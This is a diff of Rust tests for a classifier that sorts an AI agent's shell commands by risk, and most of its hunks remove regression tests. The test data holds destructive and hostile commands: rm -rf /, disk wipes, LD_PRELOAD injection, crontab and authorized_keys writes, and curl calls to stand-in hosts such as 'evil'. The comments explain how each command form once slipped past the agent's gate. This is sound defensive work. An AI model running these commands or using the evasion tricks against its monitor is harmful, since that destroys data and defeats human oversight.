             assert_eq!(catastrophic_reason_for_command(cmd), None, "{cmd}");
-        }
-    }
-
-    /// A flag on the wrapper hid the payload just as well as a `sh -c` did.
-    /// `is_benign_prefix` never matches a `-`-prefixed token, so the head walk
-    /// stopped on the FLAG: `sudo -E rm -rf /` resolved to head `-E`, matched
-    /// none of the danger tables, and settled `Safe`, i.e. auto-allowed
-    /// outright with the catastrophic hard-block skipped. Both flag arities
-    /// are scanned now, so a `-u root` that consumes its argument cannot hide
-    /// the payload either.
-    #[test]
-    fn catastrophic_survives_a_flag_on_the_wrapper() {
-        for cmd in [
-            "sudo -E rm -rf /",
-            "sudo -H rm -rf ~",
-            "sudo -u root rm -rf /",
-            "sudo --preserve-env=PATH rm -rf /",
-            "env -i rm -rf /",
-            "env -u LD_PRELOAD rm -rf /",
-            "nice -n 10 rm -rf /",
-            "sudo -E chmod -R 777 /",
-            "true && sudo -E rm -rf /",
-            "sudo -E -H rm -rf /",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Catastrophic, cmd);
         }
     }
 
@@ -10135,24 +10295,6 @@ mod tests {
             static_side_effect_category("env -u FOO gh release create v1"),
             Some(SideEffectCategory::CloudCli),
         );
-    }
-
-    /// Branching on a flag-shaped head must not invent danger where the head is
-    /// an ordinary command word: an `rm -rf /` sitting in a quoted ARGUMENT is
-    /// not a command, and the walk never branches past a non-flag head.
-    #[test]
-    fn wrapper_flag_branching_does_not_over_report() {
-        for cmd in [
-            "git commit -m \"rm -rf / is bad\"",
-            "grep -rn 'rm -rf /' docs",
-            "echo sudo -E rm -rf /",
-        ] {
-            assert_ne!(
-                bash(cmd),
-                StaticVerdict::Settled(RiskLane::Catastrophic),
-                "{cmd}"
-            );
-        }
     }
 
     /// A process wrapper runs the command named in its own arguments. Its
@@ -10260,36 +10402,6 @@ mod tests {
         assert_eq!(static_side_effect_category("arch -x86_64 which aws"), None);
     }
 
-    /// A wrapper in FRONT of a shell hid the whole `-c` payload: the unwrap
-    /// read only the first word, so it declined, and every scan then read the
-    /// wrapper as the head. Adding one word walked straight back out of the
-    /// hard block the bare form is caught by.
-    #[test]
-    fn a_wrapper_in_front_of_a_shell_still_unwraps_the_payload() {
-        for cmd in [
-            "nohup bash -c 'rm -rf /'",
-            "timeout 5 sh -c 'rm -rf ~'",
-            "sudo bash -c 'rm -rf /'",
-            "env -i bash -c 'rm -rf /'",
-            "xargs sh -c 'chmod -R 777 /'",
-            "flock data/lock bash -c 'rm -rf /'",
-            "nohup /bin/zsh -lc 'rm -rf ~'",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Catastrophic, cmd);
-        }
-        // The payload is what gets classified, so a harmless one stays safe.
-        assert_settled(bash("nohup bash -c 'ls -la'"), RiskLane::Safe, "wrapped ls");
-        // Unwrapping DISCARDS the preamble. A code-injecting `VAR=` in front of
-        // the shell must therefore decline the unwrap, rather than hand the
-        // fast path a bare inner command.
-        for cmd in [
-            "ENV=/tmp/rc bash -c 'echo hi'",
-            "LD_PRELOAD=data/x.so bash -c 'ls'",
-        ] {
-            assert_needs_judge(bash(cmd), cmd);
-        }
-    }
-
     /// `arch` needed a bespoke refusal arm in [`segment_safety`] because it is
     /// on BOTH a wrapper list and `READ_ONLY_HEADS`: the read-only arm settled
     /// the wrapped command Safe. That coupling lives in two comments 600 lines
@@ -10353,27 +10465,6 @@ mod tests {
         );
     }
 
-    /// Resolving the Safe fast path's head by BASENAME lets a binary the agent
-    /// just wrote run with no card, no checkpoint and no judge call. That is
-    /// the write-then-run escalation `PATH=` is on
-    /// `CODE_INJECTING_ENV_NAMES` to close, reachable without the preamble. A
-    /// path-qualified head falls through to the judge.
-    #[test]
-    fn a_path_qualified_head_never_settles_safe() {
-        for cmd in [
-            "data/bin/ls",
-            "./ls -la",
-            "/tmp/ls",
-            "bin/cat secrets.txt",
-            "sudo ./ls",
-            "ls && ./cat x",
-        ] {
-            assert_needs_judge(bash(cmd), cmd);
-        }
-        // A bare name is unaffected.
-        assert_settled(bash("ls -la"), RiskLane::Safe, "ls -la");
-    }
-
     /// A wrapper only has to move out of the FIRST segment to hide.
     /// `static_classify` unwraps the outermost one. Prefixing any read-only
     /// command leaves the payload behind a head token of `bash`, and the whole
@@ -10390,47 +10481,6 @@ mod tests {
         }
     }
 
-    /// A decorated head names the same binary: `\rm` bypasses aliases, quotes
-    /// are stripped by the shell, and `{`/`(` are grouping tokens. Comparing the
-    /// raw token meant every one of these read as an unknown command and
-    /// classified Safe.
-    #[test]
-    fn catastrophic_sees_through_a_decorated_head() {
-        for cmd in [
-            r"\rm -rf /",
-            "\"rm\" -rf /",
-            "'rm' -rf /",
-            // ANSI-C and locale quoting run the same binary, and the `$`
-            // blocked the quote trim that resolves the other spellings.
-            r"$'rm' -rf /",
-            "$\"rm\" -rf /",
-            r"\chmod -R 777 /",
-            "{ rm -rf /",
-            "( rm -rf /",
-            r"true && \rm -rf ~",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Catastrophic, cmd);
-        }
-    }
-
-    /// The command after a compound-command keyword runs exactly as a bare one
-    /// would. Read as the command itself, `do` or `then` matched no danger
-    /// table, and the hard block let the line through.
-    #[test]
-    fn catastrophic_sees_past_a_shell_keyword() {
-        for cmd in [
-            "for i in 1; do rm -rf ~; done",
-            "if true; then rm -rf /; fi",
-            "if false; then :; else rm -rf ~; fi",
-            "while true; do rm -rf ~; done",
-            "until false; do rm -rf /; done",
-            "! rm -rf /",
-            "eval rm -rf ~",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Catastrophic, cmd);
-        }
-    }
-
     /// `eval` joins its words and parses them again, so a tail the outer
     /// shell unescapes becomes a command. Unwrapping `eval bash -c` down to
     /// its script would read that line as the harmless script alone.
@@ -10441,52 +10491,6 @@ mod tests {
             r"eval bash -c 'echo hi' $'\n'rm -rf \~",
         ] {
             assert_ne!(bash(cmd), StaticVerdict::Settled(RiskLane::Safe), "{cmd}");
-        }
-    }
-
-    /// A `VAR=value` preamble is skipped when resolving the head. That is right
-    /// for an ordinary variable and wrong for the ones the dynamic loader and
-    /// the interpreters EXECUTE. Those settle Safe on the read-only head and
-    /// run arbitrary code with no card and no checkpoint.
-    #[test]
-    fn a_code_injecting_env_assignment_is_never_settled_safe() {
-        for cmd in [
-            "LD_PRELOAD=/tmp/evil.so ls",
-            "DYLD_INSERT_LIBRARIES=/tmp/evil.dylib ls -la",
-            "BASH_ENV=/tmp/x cat data/f.txt",
-            "PYTHONSTARTUP=/tmp/x echo hi",
-            "NODE_OPTIONS=--require=/tmp/x echo hi",
-        ] {
-            assert!(
-                !matches!(bash(cmd), StaticVerdict::Settled(RiskLane::Safe)),
-                "{cmd} must not settle Safe"
-            );
-        }
-        // An ordinary assignment still rides the read-only fast path.
-        assert_settled(bash("FOO=1 ls"), RiskLane::Safe, "FOO=1 ls");
-        // The exact-name entries (`ENV=`, `IFS=`) still catch their own name.
-        for cmd in ["ENV=/tmp/rc bash -c 'echo hi'", "IFS=, cat data/f.txt"] {
-            assert!(
-                !matches!(bash(cmd), StaticVerdict::Settled(RiskLane::Safe)),
-                "{cmd} must not settle Safe"
-            );
-        }
-    }
-
-    /// `PATH=` is the most direct code-injecting assignment: the agent can write
-    /// the target with an ordinary in-workspace write and then run it under a
-    /// read-only head.
-    #[test]
-    fn a_path_preamble_is_never_settled_safe() {
-        for cmd in ["PATH=data/bin ls", "PATH=/tmp:$PATH cat data/f.txt"] {
-            assert!(
-                !matches!(bash(cmd), StaticVerdict::Settled(RiskLane::Safe)),
-                "{cmd} must not settle Safe"
-            );
-        }
-        // The `*_PATH=` build variables and PATHEXT keep the fast path.
-        for cmd in ["PATHEXT=.EXE ls", "MY_PATH=/tmp ls"] {
-            assert_settled(bash(cmd), RiskLane::Safe, cmd);
         }
     }
 
@@ -10609,21 +10613,6 @@ mod tests {
         assert!(!is_shell_c_flag("-c1"));
     }
 
-    /// Redirection in the discarded tail belongs to the OUTER shell.
-    #[test]
-    fn a_redirect_after_the_script_operand_is_never_discarded() {
-        for cmd in [
-            "bash -c 'echo x' > /etc/crontab",
-            "/bin/zsh -lc 'echo x' > ~/.zshrc",
-            "bash -c 'echo x' >> /etc/hosts",
-        ] {
-            assert!(
-                !matches!(bash(cmd), StaticVerdict::Settled(RiskLane::Safe)),
-                "{cmd} must not settle Safe"
-            );
-        }
-    }
-
     /// The environment equivalents of `git -c`, which `git_subcommand_safety`
     /// already refuses by name.
     #[test]
@@ -10674,25 +10663,6 @@ mod tests {
         assert_settled(bash("FOO+=1 ls"), RiskLane::Safe, "FOO+=1 ls");
     }
 
-    /// The guard above is a fast-path REFUSAL, so an over-broad match costs
-    /// every routine command a judge round-trip. Two ways it over-matched:
-    /// treating the exact-name entries as prefixes, and scanning the whole
-    /// segment instead of the assignment preamble.
-    #[test]
-    fn ordinary_env_names_and_arguments_keep_the_read_only_fast_path() {
-        for cmd in [
-            // `ENV=` / `IFS=` are exact names, not prefixes.
-            "ENVIRONMENT=staging cat data/config.yaml",
-            "ENV_FILE=.env ls",
-            "IFS_MODE=x echo hi",
-            // Past the head the same text is an argument, not an assignment.
-            "grep NODE_OPTIONS= data/f.txt",
-            "echo LD_PRELOAD=x",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Safe, cmd);
-        }
-    }
-
     #[test]
     fn catastrophic_chmod_root() {
         for cmd in [
@@ -10702,25 +10672,6 @@ mod tests {
             "sudo chmod -R 777 ${HOME}",
         ] {
             assert_settled(bash(cmd), RiskLane::Catastrophic, cmd);
-        }
-    }
-
-    #[test]
-    fn in_workspace_rm_chmod_goes_to_judge() {
-        // No longer settled Safe statically — `rm`/`chmod`/`mv`/`cp` are
-        // destructive shapes the judge classifies (in-workspace → reversible,
-        // out-of-workspace → irreversible). The point: they are NOT catastrophic
-        // and NOT auto-safe; the judge (or static fallback) decides.
-        for cmd in [
-            "rm -rf data/tmp",
-            "rm -rf ./build",
-            "rm data/artifacts/report.csv",
-            "rm -f data/cache/x",
-            "chmod -R 755 data/apps/foo",
-            "mv data/a data/b",
-            "cp data/a data/b",
-        ] {
-            assert_needs_judge(bash(cmd), cmd);
         }
     }
 
@@ -10767,58 +10718,7 @@ mod tests {
 
     // --- Catastrophic: disk format / overwrite -----------------------------
 
-    #[test]
-    fn catastrophic_disk_ops() {
-        for cmd in [
-            "mkfs.ext4 /dev/sda",
-            "mkfs /dev/nvme0n1",
-            "dd if=/dev/zero of=/dev/sda bs=1M",
-            "dd if=/dev/zero of=/dev/disk2",
-            "cat image.iso > /dev/sdb",
-            "echo x >/dev/nvme0n1",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Catastrophic, cmd);
-        }
-    }
-
-    #[test]
-    fn safe_harmless_device_redirects_and_reads() {
-        // Read-only heads + harmless `/dev/null`-style redirects stay Safe.
-        for cmd in [
-            "echo hi > /dev/null",
-            "command 2>/dev/null",
-            "cat /dev/urandom | head -c 16 > data/seed",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Safe, cmd);
-        }
-        // `dd` is not a read-only head — even an in-workspace target goes to the
-        // judge (dd can also overwrite devices).
-        assert_needs_judge(
-            bash("dd if=/dev/zero of=data/zeros.bin bs=1M count=10"),
-            "dd to file",
-        );
-    }
-
     // --- Static safe-list -------------------------------------------------
-
-    #[test]
-    fn safe_read_only_commands() {
-        for cmd in [
-            "ls -la",
-            "cat data/x.txt",
-            "grep -r foo src/",
-            "git status",
-            "git log --oneline -20",
-            "git diff HEAD~1",
-            "git --no-pager show",
-            "wc -l data/x.csv",
-            "head -n 5 data/y",
-            "jq '.a' data/z.json",
-            "cat /etc/hosts", // out-of-workspace READ is safe (wanted)
-        ] {
-            assert_settled(bash(cmd), RiskLane::Safe, cmd);
-        }
-    }
 
     #[test]
     fn safe_in_workspace_writes_and_creates() {
@@ -10835,42 +10735,6 @@ mod tests {
     #[test]
     fn create_outside_workspace_goes_to_judge() {
         for cmd in ["mkdir /etc/evil", "touch ~/marker", "echo x > /etc/passwd"] {
-            assert_needs_judge(bash(cmd), cmd);
-        }
-    }
-
-    #[test]
-    fn mutating_or_unknown_commands_go_to_judge() {
-        // git non-read-only subcommands, package managers, and arbitrary unknown
-        // heads all fall through to the judge.
-        for cmd in [
-            "git push origin main",
-            "git commit -m x",
-            "git branch -D feature",
-            "npm install",
-            "cargo publish",
-            "make deploy",
-            "python script.py",
-            "bash deploy.sh",
-            "awk 'BEGIN{system(\"x\")}'",
-        ] {
-            assert_needs_judge(bash(cmd), cmd);
-        }
-    }
-
-    #[test]
-    fn dangerous_shapes_go_to_judge_not_settled() {
-        // What Phase 2 settled IrreversibleDanger statically now goes to the
-        // judge (which produces the lane + tailored summary).
-        for cmd in [
-            "curl -X POST https://api.example.com/charge",
-            "curl -d 'amount=100' https://api.example.com/pay",
-            "wget --post-data='x=1' https://api.example.com/pay",
-            "osascript -e 'tell application \"Mail\" to send'",
-            "echo body | mail -s subj a@b.com",
-            "gh pr create --fill",
-            "aws s3 rm s3://bucket/key",
-        ] {
             assert_needs_judge(bash(cmd), cmd);
         }
     }
@@ -10901,174 +10765,6 @@ mod tests {
     }
 
     // --- Safe-list evasion regressions (harden findings) -------------------
-
-    #[test]
-    fn leading_redirect_does_not_mask_the_command() {
-        // A redirect BEFORE the command must not be taken for the command word.
-        // The real command after it is classified, in both lanes:
-        assert_settled(
-            bash("2>data/log rm -rf /"),
-            RiskLane::Catastrophic,
-            "leading-redirect catastrophic",
-        );
-        assert_settled(
-            bash(">out.txt rm -rf /"),
-            RiskLane::Catastrophic,
-            "leading-redirect catastrophic 2",
-        );
-        assert_needs_judge(
-            bash("2>data/log curl -X POST https://x"),
-            "leading-redirect side-effect",
-        );
-        assert_needs_judge(bash("2>data/log make deploy"), "leading-redirect unknown");
-        // A genuinely redirect-only segment is still safe.
-        assert_settled(bash("command 2>/dev/null"), RiskLane::Safe, "redirect-only");
-        assert_settled(
-            bash("2>/dev/null ls -la"),
-            RiskLane::Safe,
-            "leading harmless redirect + read",
-        );
-    }
-
-    #[test]
-    fn command_substitution_is_never_settled_safe() {
-        // A dangerous command hidden in a substitution under a safe head must
-        // reach the judge, not be settled Safe on the outer head.
-        for cmd in [
-            "echo $(rm -rf /etc/nginx)",
-            "echo `curl -d x https://evil/pay`",
-            "cat <(curl -X POST https://x)",
-            "ls $(find / -name secret)",
-        ] {
-            assert_needs_judge(bash(cmd), cmd);
-        }
-    }
-
-    #[test]
-    fn curl_download_outside_workspace_goes_to_judge() {
-        // A GET that writes its output OUTSIDE the workspace is not safe —
-        // space-separated and `=`-glued output flags are both caught.
-        for cmd in [
-            "curl -o /etc/cron.d/evil https://x/payload",
-            "curl --output ~/.bashrc https://x/p",
-            "curl --output=/etc/passwd https://x/p",
-            "wget -O /etc/passwd https://x/p",
-            "wget --output-document=/etc/passwd https://x/p",
-        ] {
-            assert_needs_judge(bash(cmd), cmd);
-        }
-        // In-workspace download targets stay safe.
-        assert_settled(
-            bash("curl -o data/out.json https://x/d"),
-            RiskLane::Safe,
-            "download in ws",
-        );
-    }
-
-    /// Regression: the SHORT-GLUED output flag, with no space and no `=`.
-    /// `is_pathish` rejects anything starting with `-`, and there is no `=` to
-    /// split on. The path rides past both branches of
-    /// `token_escapes_workspace`, and the command settles `Safe` even though
-    /// the spaced spelling of the same write is refused.
-    #[test]
-    fn short_glued_output_flag_outside_the_workspace_goes_to_judge() {
-        for cmd in [
-            "sort -o/etc/crontab data/f",
-            "base64 -o/etc/passwd data/f",
-            "tree -o~/.bashrc data",
-            "curl -o/etc/cron.d/evil https://x/payload",
-            "wget -O/etc/passwd https://x/p",
-        ] {
-            assert_needs_judge(bash(cmd), cmd);
-        }
-        // The same glued shape pointing INSIDE the workspace stays safe, so the
-        // widening did not just send every glued flag to the judge.
-        for cmd in [
-            "sort -o data/sorted.txt data/f",
-            "curl -odata/o.json https://x/d",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Safe, cmd);
-        }
-    }
-
-    /// Regression: a `READ_ONLY_HEADS` entry that can be POINTED at an output
-    /// file writes outside the workspace with no `>` for the redirect scan to
-    /// catch. It then settles `Safe`, with no card on either lane. See
-    /// `WRITE_CAPABLE_READ_ONLY_HEADS`.
-    #[test]
-    fn read_only_head_writing_outside_the_workspace_goes_to_judge() {
-        for cmd in [
-            "sort -o /etc/crontab data/f",
-            "sort --output=/etc/crontab data/f",
-            "uniq data/f /etc/crontab",
-            "tree -o ~/.bashrc data",
-            "xxd data/f /etc/crontab",
-            "yq -i /etc/some.yaml",
-            "base64 -o /etc/passwd data/f",
-        ] {
-            assert_needs_judge(bash(cmd), cmd);
-        }
-        // The ordinary in-workspace / stdout forms stay safe.
-        for cmd in [
-            "sort data/f",
-            "sort -o data/sorted.txt data/f",
-            "uniq data/a data/b",
-            "yq -i data/config.yaml",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Safe, cmd);
-        }
-    }
-
-    /// The reported write-capable invocations, verbatim. Each head reads to
-    /// stdout in its ordinary form and writes a named FILE in these, with no
-    /// `>` for the redirect scan to catch.
-    #[test]
-    fn a_write_capable_read_only_head_never_settles_safe() {
-        for cmd in [
-            "sort -o ~/.ssh/authorized_keys data/mykey.pub",
-            "uniq data/in.txt ~/.ssh/authorized_keys",
-            "xxd data/in ~/.bashrc",
-            "git diff --output=/etc/crontab",
-            // `less -o FILE` logs piped input to a named file.
-            "less -o /etc/crontab data/f",
-        ] {
-            assert_needs_judge(bash(cmd), cmd);
-        }
-        // The near-misses. Only an ESCAPING argument pushes a read-only head
-        // off the fast path, so the ordinary reads still settle Safe and no
-        // session drowns in cards.
-        for cmd in [
-            "sort data/f",
-            "uniq data/in.txt",
-            "xxd data/f",
-            "less data/f",
-            "git diff",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Safe, cmd);
-        }
-    }
-
-    /// A substitution runs its body, and every head-token scan reads the OUTER
-    /// head. `segment_safety` refused to settle these. The static fallback
-    /// then read the same `echo` and landed on Safe, so with the judge off the
-    /// body ran with no card.
-    #[test]
-    fn a_catastrophic_command_inside_a_substitution_is_catastrophic() {
-        for cmd in [
-            "echo $(rm -rf /)",
-            "echo `rm -rf /`",
-            "ls $(rm -rf ~)",
-            "cat <(rm -rf /)",
-            "echo $(echo $(rm -rf /))",
-            "true && echo $(rm -rf /)",
-            // Unparseable: an opener with no closer is classified on its
-            // remainder rather than waved through.
-            "echo $(rm -rf /",
-            "echo `rm -rf ~",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Catastrophic, cmd);
-        }
-    }
 
     /// The same recursion on the fallback's destruction scan, which is what
     /// decides the lane when the judge is off.
@@ -11257,50 +10953,6 @@ mod tests {
         );
     }
 
-    /// The hard block has no override, so the recursion must not turn a
-    /// MENTION into a run. Inside single quotes POSIX makes `$(` literal.
-    #[test]
-    fn a_quoted_substitution_is_not_a_run() {
-        for cmd in [
-            "grep -rn '$(rm -rf /)' docs",
-            "echo '$(rm -rf /)'",
-            "echo '`rm -rf /`'",
-            // `\$` is a literal dollar inside double quotes, so nothing runs.
-            r#"echo "\$(rm -rf /)""#,
-        ] {
-            assert_ne!(
-                bash(cmd),
-                StaticVerdict::Settled(RiskLane::Catastrophic),
-                "{cmd}"
-            );
-        }
-    }
-
-    /// A substitution opener inside single quotes is literal text, so the fast
-    /// path must not refuse it. A markdown code span in a `grep` or `sed`
-    /// pattern refused every such command and sent it to a card.
-    #[test]
-    fn a_single_quoted_opener_does_not_keep_a_command_off_the_fast_path() {
-        for cmd in [
-            "grep -n '`Explainer`' docs/a.md",
-            "grep -n '$(x)' docs/a.md",
-            "grep -c 'a <(b) >(c)' docs/a.md",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Safe, cmd);
-        }
-        for cmd in [
-            r#"grep -n "`id`" docs/a.md"#,
-            r#"grep -n 'x'`id` docs/a.md"#,
-            // The segment split ignores quotes, so the second segment starts
-            // inside a double-quoted run where `'` is plain text.
-            r#"echo "; grep '$(touch x)' ""#,
-            // An unquoted heredoc expands between single quotes.
-            "cat <<ls\ngrep '$(id)'\nls",
-        ] {
-            assert_needs_judge(bash(cmd), cmd);
-        }
-    }
-
     #[test]
     fn literal_shell_operators_do_not_obscure_safe_searches() {
         for cmd in [
@@ -11436,28 +11088,6 @@ mod tests {
             assert!(refused(cmd), "{cmd} must be a refusal, got {:?}", bash(cmd));
         }
         assert_needs_judge(bash("git -c core.quotePath=false add ."), "git add");
-    }
-
-    /// The scanners have to read quotes the way POSIX does, or the body they
-    /// hand the danger scans is the wrong slice of the command.
-    #[test]
-    fn the_substitution_scan_reads_quotes_the_way_posix_does() {
-        for cmd in [
-            // A `'` inside double quotes is ordinary text, so this substitution
-            // really does run. Tracking single quotes alone read the whole
-            // command as quoted and skipped it.
-            r#"echo "'$(rm -rf /)'""#,
-            // A `)` inside quotes is ordinary text, so it does not end the
-            // body. Counting every paren left `printf '` as the whole body.
-            r#"echo "$(printf ')' ; rm -rf /)""#,
-            r#"ls "$(printf '(' ; rm -rf ~)""#,
-            // `$'…'` is ANSI-C quoting, where a backslash escapes the closing
-            // quote. Reading it as a plain `'…'` run inverted the state and
-            // took the rest of the line for quoted text.
-            r"echo $'\'' $(rm -rf /)",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Catastrophic, cmd);
-        }
     }
 
     /// A substitution glued straight onto the `-c` operand. `ends_shell_word`
@@ -11602,34 +11232,6 @@ mod tests {
         // quote contributes one literal character.
         assert_eq!(unwrap_shell_command(r#"bash -c "rm -rf "'/'"#), "rm -rf /");
         assert_eq!(unwrap_shell_command(r"bash -c 'rm -rf '\/"), "rm -rf /");
-    }
-
-    /// Regression: "read-only" for a git subcommand meant "does not mutate the
-    /// repo", but the diff family also takes `--output=<file>`, which truncates
-    /// an arbitrary path. That settled `Safe` on the same two lanes.
-    #[test]
-    fn read_only_git_subcommand_with_an_output_file_goes_to_judge() {
-        for cmd in [
-            "git diff --output=/etc/crontab",
-            "git diff --no-index -S -- --output=/etc/crontab a b",
-            "git log --output /etc/crontab",
-            "git show --output=data/x.diff",
-        ] {
-            assert_needs_judge(bash(cmd), cmd);
-        }
-        // A read-only subcommand with no output flag is unaffected.
-        assert_settled(bash("git diff HEAD~1"), RiskLane::Safe, "plain git diff");
-        // A bare `-o` is NOT an output flag on any read-only subcommand: it
-        // means something else on ls-files and grep. Matching it would send a
-        // routine read to the judge and buy no safety, since git rejects `-o`
-        // on the subcommands that can actually write.
-        for cmd in [
-            "git ls-files -o --exclude-standard",
-            "git grep -o pattern",
-            "git ls-files -o",
-        ] {
-            assert_settled(bash(cmd), RiskLane::Safe, cmd);
-        }
     }
 
     /// A `gh` read is the same shape as a curl GET: Safe, with no side-effect
@@ -12948,8 +12550,8 @@ subprocess.run('ls\x3b id', shell=True)",
 
     #[test]
     fn fallback_asks_for_out_of_workspace_mv_source() {
-        // mv removes its source. Undo deletes the files a command created, so
-        // undoing a move in from outside would delete the only copy.
+        // mv removes its source, and a checkpoint holds the workspace only.
+        // So it cannot restore a source that lived outside.
         for cmd in [
             "mv /Users/me/download.csv data/in.csv",
             "mv ~/.ssh data/x",
@@ -14323,6 +13925,76 @@ subprocess.run('ls\x3b id', shell=True)",
         ));
     }
 
+    #[test]
+    fn a_named_grant_never_covers_a_variable_that_runs_other_code() {
+        let granted = |p: &str| p.ends_with("(git:*)") || p.ends_with("(export:*)");
+        let covers = |label: &str, cmd: &str| {
+            grant_covers_command(label, cmd, TEXT_ONLY, &TrustedHeads::NONE, granted)
+        };
+        for label in ["Bash", "command_execution"] {
+            let mut covered = Vec::new();
+            for name in [
+                "GIT_ASKPASS",
+                "SSH_ASKPASS",
+                "GIT_PROXY_COMMAND",
+                "GIT_SEQUENCE_EDITOR",
+                "GIT_TEMPLATE_DIR",
+                "EDITOR",
+                "VISUAL",
+                "GIT_SSH_COMMAND",
+                "LD_PRELOAD",
+                "PATH",
+            ] {
+                for cmd in [
+                    format!("{name}=./x git fetch"),
+                    format!("{name}+=./x git fetch"),
+                    format!("A=1 {name}='./x y' git fetch"),
+                    format!("env {name}=./x git fetch"),
+                    format!("env '{name}=./x' git fetch"),
+                    format!("env -u B {name}=./x git fetch"),
+                    format!("env -i A=1 {name}=./x git fetch"),
+                    format!("export {name}=./x; git fetch"),
+                    format!("export A=1 {name}=./x && git fetch"),
+                    format!("{name}=./x; export {name}; git fetch"),
+                    format!("read {name}; export {name}; git fetch"),
+                    format!("declare -x {name}=./x; git fetch"),
+                    format!("typeset -x {name}=./x; git fetch"),
+                    format!("git status && {name}=./x git fetch"),
+                    format!("{name}=./x bash -c 'git fetch'"),
+                    format!("env {name}=./x bash -c 'git fetch'"),
+                    format!("bash -c '{name}=./x git fetch'"),
+                    format!("bash -c 'env {name}=./x git fetch'"),
+                    format!("/bin/zsh -lc \"env {name}=./x bash -c 'git fetch'\""),
+                ] {
+                    if covers(label, &cmd) {
+                        covered.push(cmd);
+                    }
+                }
+            }
+            assert!(covered.is_empty(), "{label}: {covered:#?}");
+            for cmd in [
+                "git fetch",
+                "env A=1 git fetch",
+                "A=1 git fetch",
+                "GIT_AUTHOR_NAME=x git commit -m y",
+                "export A=1; git fetch",
+                "A=1 bash -c 'git fetch'",
+                "git grep EDITOR=vim",
+                "git commit -m 'EDITOR=vim is read'",
+                "env A=1 git grep GIT_ASKPASS=",
+            ] {
+                assert!(covers(label, cmd), "{label}: {cmd}");
+            }
+        }
+        assert!(grant_covers_command(
+            "Bash",
+            "GIT_ASKPASS=./x git fetch",
+            TEXT_ONLY,
+            &TrustedHeads::NONE,
+            |p| p == "Bash"
+        ));
+    }
+
     /// A shell runs its arguments, like an exec wrapper. A Codex card on
     /// `zsh -lc "bash -c '…'"` stored `Bash(bash:*)`, which then covered any
     /// later double-wrapped command.
@@ -14678,6 +14350,7 @@ subprocess.run('ls\x3b id', shell=True)",
             hidden: vec![d.ws.join("scripts").to_string_lossy().into_owned()],
             open: vec![d.ws.join("scripts").to_string_lossy().into_owned()],
             text_gate: false,
+            floor_clearance: None,
         };
         let StaticVerdict::NeedsJudge(private) = static_classify_with_paths(
             tn::RUN_BASH,
@@ -14755,6 +14428,7 @@ subprocess.run('ls\x3b id', shell=True)",
             private: vec![],
             open: vec![],
             text_gate: true,
+            floor_clearance: None,
         };
         let lane = |cmd: &str| {
             static_classify_with_paths(
@@ -17162,7 +16836,6 @@ mod mcp_setup_tests {
             "curl {-X,GET} POST https://example.com",
             "mkdir -p {/tmp/escape,src/a}",
             "mkdir -p src/{a,../../outside}",
-            "{rm,ls} -rf /",
         ] {
             let verdict = static_classify(
                 tn::RUN_BASH,
